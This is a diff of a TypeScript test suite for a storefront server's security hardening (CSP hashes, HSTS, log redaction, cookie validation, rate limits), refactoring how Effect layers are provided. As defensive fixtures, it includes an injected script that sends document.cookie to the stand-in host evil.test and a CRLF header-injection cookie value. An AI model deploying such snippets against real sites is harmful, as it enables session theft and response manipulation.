@@ -42,7 +42,7 @@ import { fakeNetwork, json } from '@app/storefront-foundation/testing';
 import type { SeenRequest } from '@app/storefront-foundation/testing';
 import { makeStorefrontProblem, StorefrontProblemSchema } from '@app/commerce-storefront-api-contracts/problems';
 import { ContentUseSchema } from '@app/content-contracts/use';
-import { Deferred, Duration, Effect, Fiber, Layer, Option, Redacted, Result, Schema, Tracer } from 'effect';
+import { Context, Deferred, Duration, Effect, Fiber, Layer, Option, Redacted, Result, Schema, Tracer } from 'effect';
 import { Digest } from 'effect/crypto';
 import { Headers as HttpHeaders } from 'effect/http';
 import { describe, expect, it } from 'effect-rstest';
@@ -80,16 +80,20 @@ const refusal = (code: 'PRODUCT_DATA_UNAVAILABLE', headers: Readonly<Record<stri
   );
 
 const calls = (count: number) => Array.from({ length: count }, (_, index) => index);
-const sessionOf = (cookie: string) =>
-  Effect.flatMap(Effect.service(CustomerSessionPort), (port) => port.read(new Headers({ cookie })));
-const readMarket = (selection: { marketId: typeof marketOne; sellingLegalEntityId: typeof sellerOne }) =>
-  Effect.flatMap(Effect.service(MarketFacts), (facts) => facts.read({ context: context(), selection }));
+const readMarket = (
+  layer: ReturnType<typeof pageLayer>,
+  selection: { marketId: typeof marketOne; sellingLegalEntityId: typeof sellerOne },
+) =>
+  Effect.flatMap(Layer.build(layer), (page) =>
+    Effect.provideContext(
+      MarketFacts.use((facts) => facts.read({ context: context(), selection })),
+      page,
+    ),
+  );
 const legalEntities = (network: ReturnType<typeof fakeNetwork>) =>
   network.seen.filter(isToken).map((seen) => new URLSearchParams(seen.body).get('legal_entity_id'));
 
-const hashesOf = (html: string) => inlineScriptHashSources(html).pipe(Effect.provide(Digest.layerWebCrypto));
-
-describe('D3: the content security policy and the inline scripts of the framework', () => {
+it.layer(Digest.layerWebCrypto)('D3: the content security policy and the inline scripts of the framework', (suite) => {
   const nonce = 'abc123';
   const template = [
     '<html><head><script src="/static/js/a.js" async></script>',
@@ -98,9 +102,9 @@ describe('D3: the content security policy and the inline scripts of the framewor
     '</head><body></body></html>',
   ].join('');
 
-  it.effect('states the exact inline scripts of a build as hash sources, and an external script as none', () =>
+  suite.effect('states the exact inline scripts of a build as hash sources, and an external script as none', () =>
     Effect.gen(function* stated() {
-      const sources = yield* hashesOf(template);
+      const sources = yield* inlineScriptHashSources(template);
       expect(sources).toHaveLength(2);
       for (const source of sources) {
         expect(source).toMatch(/^'sha256-[\w+/]{43}='$/u);
@@ -111,27 +115,27 @@ describe('D3: the content security policy and the inline scripts of the framewor
     }),
   );
 
-  it.effect(
+  suite.effect(
     'a script of another text has another hash, so a script that starts like the framework’s is not allowed',
     () =>
       Effect.gen(function* lookalikes() {
-        const allowed = new Set(yield* hashesOf(template));
+        const allowed = new Set(yield* inlineScriptHashSources(template));
         const injected =
           '<script>document.currentScript.remove();new Image().src="//evil.test/?c="+document.cookie</script>';
         const lookalike = '<script async>(()=>{"use strict";fetch("//evil.test")})()</script>';
         for (const script of [injected, lookalike, '<script>window._SSR_DATA = {}</script>']) {
-          for (const source of yield* hashesOf(script)) {
+          for (const source of yield* inlineScriptHashSources(script)) {
             expect(allowed.has(source)).toBe(false);
           }
         }
       }),
   );
 
-  it.effect(
+  suite.effect(
     'the policy allows exactly the nonce of the response and the hashes of the build, and never unsafe-inline for scripts',
     () =>
       Effect.gen(function* policyOf() {
-        const sources = yield* hashesOf(template);
+        const sources = yield* inlineScriptHashSources(template);
         const policy = contentSecurityPolicy({ scriptHashes: sources, scriptNonce: nonce });
         expect(policy).toContain(`script-src 'self' 'nonce-${nonce}' ${sources.join(' ')};`);
         expect(policy.split(';').find((part) => part.includes('script-src'))).not.toContain('unsafe-inline');
@@ -178,7 +182,7 @@ describe('hardening: HSTS', () => {
         reads: () => Effect.succeed('VIEW' as const),
         request: getRequest({ method: 'POST' }),
         security: { hstsIncludeSubDomains: false },
-      }).pipe(Effect.provide(layer));
+      }).pipe(Effect.provideContext(yield* Layer.build(layer)));
       expect(decision.kind === 'ANSWER' && decision.response.headers.get('strict-transport-security')).toBe(
         'max-age=31536000',
       );
@@ -195,7 +199,7 @@ describe('D1: the gate checks the host allowlist before it asks anyone', () => {
           profile: decodeProfile(),
           reads: () => Effect.succeed('VIEW' as const),
           request: getRequest({ headers: { host } }),
-        }).pipe(Effect.provide(layer));
+        }).pipe(Effect.provideContext(yield* Layer.build(layer)));
         expect(decision.kind === 'ANSWER' && decision.response.status).toBe(404);
       }
       expect(asked).toEqual([]);
@@ -203,7 +207,7 @@ describe('D1: the gate checks the host allowlist before it asks anyone', () => {
   );
 });
 
-describe('D4: what the logs and traces of the server show of a request', () => {
+it.layer(redactedObservability([]))('D4: what the logs and traces of the server show of a request', (suite) => {
   const profileId = '77777777-7777-4777-8777-777777777777';
 
   it('the identifier of a person or an account is withheld from a URL, a catalog id is not', () => {
@@ -302,7 +306,7 @@ describe('D4: what the logs and traces of the server show of a request', () => {
     expect(redactText(line, [Redacted.make(secret)])).toBe('{"message":"value [REDACTED] here"}');
   });
 
-  it.effect('a span records the query of its URL without a credential', () =>
+  suite.effect('a span records the query of its URL without a credential', () =>
     Effect.gen(function* query() {
       const current = yield* Effect.withSpan('read', { kind: 'client' })(
         Effect.gen(function* inside() {
@@ -312,10 +316,10 @@ describe('D4: what the logs and traces of the server show of a request', () => {
         }),
       );
       expect(current.attributes.get('url.query')).toBe('page=2&access_token=[REDACTED]');
-    }).pipe(Effect.provide(redactedObservability([]))),
+    }),
   );
 
-  it.effect('a span records the URL it was given without the identifier of a person', () =>
+  suite.effect('a span records the URL it was given without the identifier of a person', () =>
     Effect.gen(function* span() {
       const current = yield* Effect.withSpan('read', { kind: 'client' })(
         Effect.gen(function* inside() {
@@ -332,10 +336,10 @@ describe('D4: what the logs and traces of the server show of a request', () => {
       );
       // Only URL attributes are rewritten: another attribute is the caller's own to keep clean.
       expect(current.attributes.get('other')).toBe(`retail-profiles/${profileId}`);
-    }).pipe(Effect.provide(redactedObservability([]))),
+    }),
   );
 
-  it.effect('Effect’s own header redaction list also covers the session and the anti-forgery header', () =>
+  suite.effect('Effect’s own header redaction list also covers the session and the anti-forgery header', () =>
     Effect.gen(function* names() {
       const stated = yield* Effect.service(HttpHeaders.CurrentRedactedNames);
       for (const name of ['authorization', 'cookie', 'ontos-customer-session', 'x-csrf-token']) {
@@ -344,7 +348,7 @@ describe('D4: what the logs and traces of the server show of a request', () => {
       expect([...REDACTED_HEADER_NAMES]).toContain('ontos-customer-session');
       const traced = yield* Effect.service(Tracer.Tracer);
       expect(traced).toBeDefined();
-    }).pipe(Effect.provide(redactedObservability([]))),
+    }),
   );
 });
 
@@ -395,6 +399,8 @@ describe('D7 and D8: cookies are read as sent', () => {
 
   it.effect('a session that is not a plain reference is no session at all', () =>
     Effect.gen(function* sessions() {
+      const port = Context.get(yield* Layer.build(CustomerSessionPort.fromCookie), CustomerSessionPort);
+      const sessionOf = (cookie: string) => port.read(new Headers({ cookie }));
       for (const cookie of [
         `${CUSTOMER_SESSION_COOKIE}=abc%0d%0aX-Evil%3A%20y`,
         `${CUSTOMER_SESSION_COOKIE}=short`,
@@ -406,7 +412,7 @@ describe('D7 and D8: cookies are read as sent', () => {
         expect(Option.isNone(yield* sessionOf(cookie))).toBe(true);
       }
       expect(Option.isSome(yield* sessionOf(`${CUSTOMER_SESSION_COOKIE}=valid.session_reference-123~+/=`))).toBe(true);
-    }).pipe(Effect.provide(CustomerSessionPort.fromCookie)),
+    }),
   );
 
   it.effect('a session that is no reference is never sent by the protected read', () =>
@@ -429,7 +435,7 @@ describe('D7 and D8: cookies are read as sent', () => {
           unitId,
           variantRef: variantRef(),
         }),
-      ).pipe(Effect.provide(layer));
+      ).pipe(Effect.provideContext(yield* Layer.build(layer)));
       expect(answer).toMatchObject({ code: 'CUSTOMER_SESSION_INVALID', outcome: 'SESSION_REFUSED' });
       expect(network.seen).toEqual([]);
     }),
@@ -446,9 +452,7 @@ describe('D9: a visitor’s Market choice is checked against the owner’s choic
   it.effect('answers a seller the owner does not offer as an invalid selection and asks no issuer for it', () =>
     Effect.gen(function* foreign() {
       const network = fakeNetwork([token, [isContext, json(200, offered)]]);
-      const answer = yield* readMarket({ marketId: marketOne, sellingLegalEntityId: sellerTwo }).pipe(
-        Effect.provide(pageLayer(network)),
-      );
+      const answer = yield* readMarket(pageLayer(network), { marketId: marketOne, sellingLegalEntityId: sellerTwo });
       expect(answer).toEqual({ outcome: 'INVALID_SELECTION' });
       expect(legalEntities(network)).toEqual([null]);
       expect(network.seen.filter(isContext)).toHaveLength(1);
@@ -458,10 +462,8 @@ describe('D9: a visitor’s Market choice is checked against the owner’s choic
   it.effect('answers a Market of another seller than the one it names as invalid too', () =>
     Effect.gen(function* pair() {
       const network = fakeNetwork([token, [isContext, json(200, offered)]]);
-      const otherMarket = Schema.decodeSync(StorefrontMarketIdSchema)('0198c000-0000-7000-8000-0000000000b9');
-      const answer = yield* readMarket({ marketId: otherMarket, sellingLegalEntityId: sellerOne }).pipe(
-        Effect.provide(pageLayer(network)),
-      );
+      const otherMarket = yield* Schema.decodeEffect(StorefrontMarketIdSchema)('0198c000-0000-7000-8000-0000000000b9');
+      const answer = yield* readMarket(pageLayer(network), { marketId: otherMarket, sellingLegalEntityId: sellerOne });
       expect(answer).toEqual({ outcome: 'INVALID_SELECTION' });
     }),
   );
@@ -469,9 +471,7 @@ describe('D9: a visitor’s Market choice is checked against the owner’s choic
   it.effect('reads for the seller of a choice the owner offers', () =>
     Effect.gen(function* chosen() {
       const network = fakeNetwork([token, [isContext, json(200, offered)]]);
-      yield* readMarket({ marketId: marketOne, sellingLegalEntityId: sellerOne }).pipe(
-        Effect.provide(pageLayer(network)),
-      );
+      yield* readMarket(pageLayer(network), { marketId: marketOne, sellingLegalEntityId: sellerOne });
       expect(legalEntities(network)).toEqual([null, sellerOne]);
       const selected = network.seen.findLast(isContext);
       expect(selected?.url.searchParams.get('sellingLegalEntityId')).toBe(sellerOne);
@@ -492,9 +492,7 @@ describe('D9: a visitor’s Market choice is checked against the owner’s choic
         }),
       );
       const network = fakeNetwork([token, [isContext, json(200, offered)]]);
-      yield* readMarket({ marketId: marketOne, sellingLegalEntityId: sellerOne }).pipe(
-        Effect.provide(pageLayer(network, 8, profile)),
-      );
+      yield* readMarket(pageLayer(network, 8, profile), { marketId: marketOne, sellingLegalEntityId: sellerOne });
       expect(network.seen.filter(isContext)).toHaveLength(1);
     }),
   );
@@ -507,15 +505,20 @@ describe('D11: the Content answer is for the subject asked', () => {
     const { subject: _dropped, ...rest } = exampleBody('contents.product-read', 200);
     const body = stated === undefined ? rest : { ...rest, subject: stated };
     const network = fakeNetwork([token, [(seen) => seen.url.pathname.includes('/contents/'), json(200, body)]]);
-    return Effect.flatMap(Effect.service(ContentFacts), (facts) =>
-      facts.read({
-        context: context(),
-        pageUse: Schema.decodeUnknownSync(ContentUseSchema)(
-          askedProduct ? { subject: productRef(), useKey } : { useKey },
+    return Effect.flatMap(Layer.build(pageLayer(network)), (page) =>
+      Effect.provideContext(
+        Effect.flatMap(Effect.service(ContentFacts), (facts) =>
+          facts.read({
+            context: context(),
+            pageUse: Schema.decodeUnknownSync(ContentUseSchema)(
+              askedProduct ? { subject: productRef(), useKey } : { useKey },
+            ),
+            scope: { kind: 'TENANT' },
+          }),
         ),
-        scope: { kind: 'TENANT' },
-      }),
-    ).pipe(Effect.provide(pageLayer(network)), Effect.result);
+        page,
+      ),
+    ).pipe(Effect.result);
   };
 
   it.effect('refuses the text of another Product, and of a subject where none was asked, as a mismatch', () =>
@@ -544,12 +547,19 @@ describe('D11: the Content answer is for the subject asked', () => {
 const answered = (outage: Response) => {
   const network = fakeNetwork([token, [isProduct, outage]]);
   const { layer } = recordingResolution(okOutcome());
-  return releaseGate({
-    profile: decodeProfile(),
-    reads: ({ context: page }) =>
-      Effect.flatMap(Effect.service(ProductFacts), (facts) => facts.read({ context: page, productRef: productRef() })),
-    request: getRequest(),
-  }).pipe(Effect.provide(Layer.merge(layer, pageLayer(network))));
+  return Effect.flatMap(Layer.build(Layer.merge(layer, pageLayer(network))), (services) =>
+    Effect.provideContext(
+      releaseGate({
+        profile: decodeProfile(),
+        reads: ({ context: page }) =>
+          Effect.flatMap(Effect.service(ProductFacts), (facts) =>
+            facts.read({ context: page, productRef: productRef() }),
+          ),
+        request: getRequest(),
+      }),
+      services,
+    ),
+  );
 };
 
 describe('D12: the wait an owner asks for is passed on', () => {
@@ -573,11 +583,9 @@ describe('D12: the wait an owner asks for is passed on', () => {
 describe('hardening: the Storefront API limits are kept in this process', () => {
   it.effect('never has more calls in flight than the API allows', () =>
     Effect.gen(function* inFlight() {
-      const limits = yield* CallLimits.pipe(
-        Effect.provide(
-          CallLimits.layerWith({ inFlight: STOREFRONT_API_MAXIMUM_IN_FLIGHT, rate: { requests: 10_000, seconds: 1 } }),
-        ),
-      );
+      const limits = yield* Layer.build(
+        CallLimits.layerWith({ inFlight: STOREFRONT_API_MAXIMUM_IN_FLIGHT, rate: { requests: 10_000, seconds: 1 } }),
+      ).pipe(Effect.map(Context.get(CallLimits)));
       const gate = yield* Deferred.make<boolean>();
       let running = 0;
       let highest = 0;
@@ -600,9 +608,9 @@ describe('hardening: the Storefront API limits are kept in this process', () => 
 
   it.effect('takes no token for a call that waits for a slot and is abandoned before it gets one', () =>
     Effect.gen(function* abandoned() {
-      const limits = yield* CallLimits.pipe(
-        Effect.provide(CallLimits.layerWith({ inFlight: 1, rate: { requests: 3, seconds: 1000 } })),
-      );
+      const limits = yield* Layer.build(
+        CallLimits.layerWith({ inFlight: 1, rate: { requests: 3, seconds: 1000 } }),
+      ).pipe(Effect.map(Context.get(CallLimits)));
       const gate = yield* Deferred.make<boolean>();
       const slow = yield* Effect.forkChild(limits.limited(Deferred.await(gate)));
       yield* Effect.yieldNow;
@@ -620,7 +628,7 @@ describe('hardening: the Storefront API limits are kept in this process', () => 
 
   it.effect('refuses the call after the 300th within 5 seconds, with the wait for the next token, and refills', () =>
     Effect.gen(function* bucket() {
-      const limits = yield* CallLimits.pipe(Effect.provide(CallLimits.layer));
+      const limits = yield* Layer.build(CallLimits.layer).pipe(Effect.map(Context.get(CallLimits)));
       for (let made = 0; made < 300; made += 1) {
         yield* limits.limited(Effect.void);
       }
@@ -649,7 +657,7 @@ describe('hardening: the Storefront API limits are kept in this process', () => 
             facts.read({ context: context(), productRef: productRef() }),
           ).pipe(Effect.result),
         { concurrency: 1 },
-      ).pipe(Effect.provide(layer));
+      ).pipe(Effect.provideContext(yield* Layer.build(layer)));
       expect(network.seen.filter(isProduct)).toHaveLength(300);
       expect(outcomes.filter((outcome) => Result.isFailure(outcome))).toHaveLength(2);
     }),
